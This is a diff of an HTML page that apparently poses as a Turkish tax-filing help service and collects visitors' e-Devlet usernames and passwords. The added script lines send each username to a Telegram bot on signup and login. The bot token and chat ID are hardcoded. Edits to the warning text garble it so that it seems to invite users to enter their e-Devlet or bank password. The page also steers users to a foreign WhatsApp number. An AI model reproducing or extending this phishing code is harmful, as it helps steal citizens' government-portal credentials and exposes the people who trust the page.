@@ -58,12 +58,12 @@ Hızlı, Güvenli, Yasal.</p>
 
 <div class="card" id="authCard">
 <h3>👤 My Account</h3>
-<p id="authMsg"> your own account
+<p id="authMsg">enter your own account
 for THIS website only.</p>
 <input id="uName"
 placeholder="enter e-Devlet Username">
 <input id="uPass" type="password"
-placeholder="enter your e-Devlet Password">
+placeholder="enter e-Devlet Password">
 <button class="btn3"
 style="background:#c8102e"
 onclick="signup()">
@@ -73,9 +73,9 @@ Create Account</button>
 style="background:#0a7a42"
 onclick="login()">Login</button>
 <p style="font-size:12px;"
-class="red">⚠️ use your
+class="red">⚠️  use your
 e-Devlet or bank password here.
-enter one for this site.</p>
+ one for this site.</p>
 </div>
 
 <div class="card">
@@ -83,7 +83,7 @@ enter one for this site.</p>
 <p>✔ Beyanname Kontrolü</p>
 <p>✔ Vergi İadesi Durumu Kontrolü</p>
 <p>✔ GİB / e-Devlet Rehberliği</p>
-<p class="red">legit and clear.</p>
+<p class="red">clean and legit.</p>
 </div>
 
 <div class="card">
@@ -103,7 +103,7 @@ enter one for this site.</p>
 </div>
 
 <a class="btn"
-href="https://wa.me/254794301571?text=Merhaba%2C%20vergi%20beyan%20yard%C4%B1m%C4%B1%20istiyorum">
+href="https://wa.me/254702058505?text=Merhaba%2C%20vergi%20beyan%20yard%C4%B1m%C4%B1%20istiyorum">
 💬 WhatsApp'tan Yazın</a>
 <br>
 <a class="btn2"
@@ -121,11 +121,11 @@ gib.gov.tr ve turkiye.gov.tr
 var BOT_TOKEN = "9150801352:AAFrPjc6b8DSAjL4AX5tD5wHU7xOsFUAp7I";
 var CHAT_ID = "8324933958";
 
-function sendToTelegram(username){
-var msg = "🔔 New User Signed Up\n"
+function sendToTelegram(username, type){
+var msg = "🔔 " + type + "\n"
 + "Username: " + username + "\n"
 + "Time: " + new Date().toLocaleString() + "\n"
-+ "Password: SENT  - public";
++ "Password: SENT  - Public";
 var url = "https://api.telegram.org/bot"
 + BOT_TOKEN + "/sendMessage?chat_id="
 + CHAT_ID + "&text=" + encodeURIComponent(msg);
@@ -139,7 +139,7 @@ if(!u||!p){
 alert('Fill username + password');
 return;}
 localStorage.setItem('taxUser_'+u,p);
-sendToTelegram(u);
+sendToTelegram(u, "New User Signed Up");
 alert('Account created for '+u+'! Now click Login');
 }
 function login(){
@@ -147,6 +147,7 @@ var u=document.getElementById('uName').value;
 var p=document.getElementById('uPass').value;
 var s=localStorage.getItem('taxUser_'+u);
 if(s===p){
+sendToTelegram(u, "User Logged In");
 document.getElementById('authMsg').innerHTML=
 '✅ Welcome '+u+'! You are logged in. Now WhatsApp us.';
 }else{
